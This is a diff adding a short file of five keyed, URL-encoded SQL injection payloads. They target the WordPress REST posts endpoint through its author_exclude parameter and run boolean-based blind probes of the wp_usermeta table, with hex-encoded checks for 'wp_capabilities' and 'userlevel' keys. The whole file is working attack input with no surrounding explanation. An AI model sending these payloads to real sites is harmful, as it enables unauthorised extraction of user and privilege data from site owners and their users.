@@ -1,0 +1,5 @@
+k1	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20GROUP_CONCAT(meta_key)%20FROM%20wp_usermeta))%3E50--%20-
+k2	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20GROUP_CONCAT(meta_key)%20FROM%20wp_usermeta))%3E200--%20-
+k3	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20GROUP_CONCAT(meta_value)%20FROM%20wp_usermeta))%3E200--%20-
+k4	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20meta_value%20FROM%20wp_usermeta%20WHERE%20meta_key%3D0x77705f6361706162696c6974696573%20LIMIT%201)%20IS%20NOT%20NULL--%20-
+k5	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_usermeta%20WHERE%20meta_key%20LIKE%200x25757365726c6576656c25)%3E0--%20-
